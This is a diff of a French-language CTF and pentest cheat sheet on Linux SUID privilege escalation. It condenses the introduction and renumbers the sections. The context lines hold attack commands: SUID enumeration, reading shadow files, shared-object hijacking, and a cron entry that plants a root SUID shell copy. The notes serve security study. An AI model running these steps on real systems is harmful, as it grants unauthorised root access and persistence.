@@ -1,33 +1,11 @@
 # SUID (Set-User-ID) — Linux PrivEsc
 
-> Un binaire SUID s'exécute avec les privilèges de son **propriétaire** (souvent `root`), pas de l'utilisateur qui le lance. C'est un vecteur classique en CTF/pentest et l'un des premiers réflexes après `sudo -l`.
+> Un binaire SUID s'exécute avec les privilèges de son **propriétaire** (souvent `root`), pas de l'utilisateur qui le lance. C'est un vecteur classique en CTF/pentest et l'un des premiers réflexes après `sudo -l`.  
+> Le bit `u+s` / `4000` remplace le `x` du propriétaire (`-rwsr-xr-x`) et donne un **euid = 0** au process. Les shells modernes droppent souvent cet euid : utilise **`-p`** pour le préserver (`bash -p`, `sh -p`).
 
 ---
 
-## 1. Comprendre le bit SUID
-
-```bash
-ls -la /usr/bin/passwd
-# -rwsr-xr-x 1 root root ... /usr/bin/passwd
-#        ^  le 's' remplace 'x' pour l'utilisateur propriétaire
-```
-
-| Bit | Valeur | Rôle |
-|---|---|---|
-| SUID | `u+s` / `4000` | Exécution avec l'UID du propriétaire |
-| SGID | `g+s` / `2000` | Exécution avec le GID du groupe |
-| Sticky | `t` / `1000` | `/tmp` : seul le propriétaire peut supprimer son fichier |
-
-**Important** : une fois le binaire lancé, ton process a un **euid = 0** (effectif), même si ton `uid` réel reste 1000. Les shells modernes (`bash`, `sh`) droppent souvent cet euid : utilise **`-p`** (`bash -p`, `sh -p`) pour préserver l'euid.
-
-```bash
-id
-# uid=1000(user) gid=1000(user) euid=0(root) groups=1000(user)
-```
-
----
-
-## 2. Énumération
+## 1. Énumération
 
 ```bash
 # Tous les SUID
@@ -51,7 +29,7 @@ SUID **intéressants / suspects** : `find`, `vim`, `nmap`, `python*`, `bash`, `c
 
 ---
 
-## 3. Schéma général
+## 2. Schéma
 
 ```
 SUID trouvé (owner root, -rwsr-xr-x)
@@ -68,7 +46,7 @@ SUID trouvé (owner root, -rwsr-xr-x)
 
 ---
 
-## 4. Cas A — SUID connu : GTFOBins
+## 3. Cas A — SUID connu : GTFOBins
 
 Référence : https://gtfobins.github.io/#+suid
 
@@ -136,7 +114,7 @@ tar -xf /tmp/shadow.tar -C /tmp
 
 ---
 
-## 5. Cas B — SUID custom : PATH hijack (très fréquent)
+## 4. Cas B — SUID custom : PATH hijack (très fréquent)
 
 Le binaire appelle une commande **sans chemin absolu**.
 
@@ -178,7 +156,7 @@ ltrace /usr/local/bin/backup 2>&1 | head
 
 ---
 
-## 6. Cas C — SUID custom : shared object (.so) hijack
+## 5. Cas C — SUID custom : shared object (.so) hijack
 
 ### Détection
 
@@ -218,7 +196,7 @@ gcc -shared -fPIC -o /path/writable/libcustom.so /tmp/libcustom.c
 
 ---
 
-## 7. Cas D — SUID + lecture / écriture arbitraire
+## 6. Cas D — SUID + lecture / écriture arbitraire
 
 Certains SUID ne donnent pas de shell direct, mais te laissent lire ou écraser des fichiers sensibles.
 
@@ -246,7 +224,7 @@ echo 'cp /bin/bash /tmp/rb && chmod +s /tmp/rb' >> /etc/cron.d/pwn
 
 ---
 
-## 8. Cas E — SUID sur interpréteurs / binaires surprenants
+## 7. Cas E — SUID sur interpréteurs / binaires surprenants
 
 Toujours vérifier GTFOBins, même pour des outils qui semblent anodins :
 
@@ -268,7 +246,7 @@ id
 
 ---
 
-## 9. Cas F — Analyse d'un binaire custom (workflow)
+## 8. Cas F — Analyse d'un binaire custom (workflow)
 
 ```bash
 file /usr/local/bin/weird
@@ -293,7 +271,7 @@ Si ça reste opaque : radare2/Ghidra (`r2 -A`, `afl`, `pdf @ main`).
 
 ---
 
-## 10. Cas réels / plateformes
+## 9. Cas réels / plateformes
 
 | Machine / Room | Pattern |
 |---|---|
@@ -304,7 +282,7 @@ Si ça reste opaque : radare2/Ghidra (`r2 -A`, `afl`, `pdf @ main`).
 
 ---
 
-## 11. Outils utiles
+## 10. Outils utiles
 
 | Outil | Usage |
 |---|---|
@@ -316,7 +294,7 @@ Si ça reste opaque : radare2/Ghidra (`r2 -A`, `afl`, `pdf @ main`).
 
 ---
 
-## 12. Erreurs fréquentes (anti-patterns)
+## 11. Erreurs fréquentes (anti-patterns)
 
 - Oublier `-p` sur `bash`/`sh` → l'euid root est droppé.
 - Ne tester que les SUID "standards" et ignorer les binaires custom.
@@ -327,7 +305,7 @@ Si ça reste opaque : radare2/Ghidra (`r2 -A`, `afl`, `pdf @ main`).
 
 ---
 
-## 13. Checklist
+## 12. Checklist
 
 ```text
 [ ] find / -perm -4000 -type f -exec ls -la {} \; 2>/dev/null
@@ -344,6 +322,7 @@ Si ça reste opaque : radare2/Ghidra (`r2 -A`, `afl`, `pdf @ main`).
 ---
 
 ## Références
+
 - https://gtfobins.github.io/#+suid
 - https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html#suid
 - https://man7.org/linux/man-pages/man2/setuid.2.html
